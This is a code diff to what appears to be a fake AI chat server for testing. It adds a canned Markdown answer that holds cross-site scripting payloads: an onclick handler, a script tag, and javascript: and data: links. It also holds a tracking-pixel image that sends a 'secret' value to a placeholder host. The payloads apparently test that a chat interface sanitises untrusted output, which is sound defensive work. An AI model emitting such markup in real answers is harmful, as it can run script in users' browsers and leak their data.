@@ -44,6 +44,20 @@ const ANSWERS: [RegExp, (match: RegExpMatchArray) => Answer][] = [
       ],
     }),
   ],
+  // Everything an answer could do to a page that trusts it.
+  [
+    /^Show me Markdown$/,
+    () => ({
+      text: [
+        '## A heading',
+        'Some **bold** text, <b onclick="alert(1)">raw HTML</b> and <script>window.hacked = true</script>.',
+        '[good](https://example.com/docs) [bad](javascript:window.hacked=true) [worse](data:text/html,hi)',
+        '![secret](https://tracker.example.com/pixel.png?q=secret)',
+        '| Name | Count |\n| --- | --- |\n| Stories | 3 |',
+        "```ts\nconst greeting: string = 'Hello'\n```",
+      ].join('\n\n'),
+    }),
+  ],
   [/^Count slowly$/, () => ({ text: Array.from({ length: 300 }, (_, i) => `number ${i + 1}`).join(', ') })],
   [/.*/s, ([text]) => ({ text: `You said: ${text}` })],
 ]
@@ -87,6 +101,7 @@ const server = createServer(async (request, response) => {
     send({ tool_calls: [{ index: 0, id: `call_${++calls}`, function: { name, arguments: JSON.stringify(args) } }] })
   }
   send({}, call ? 'tool_calls' : 'stop')
+  response.write(`data: ${JSON.stringify({ choices: [], usage: { prompt_tokens: 1200, completion_tokens: 34 } })}\n\n`)
   response.end('data: [DONE]\n\n')
 })
 server.listen(FAKE_AI_PORT, '127.0.0.1')
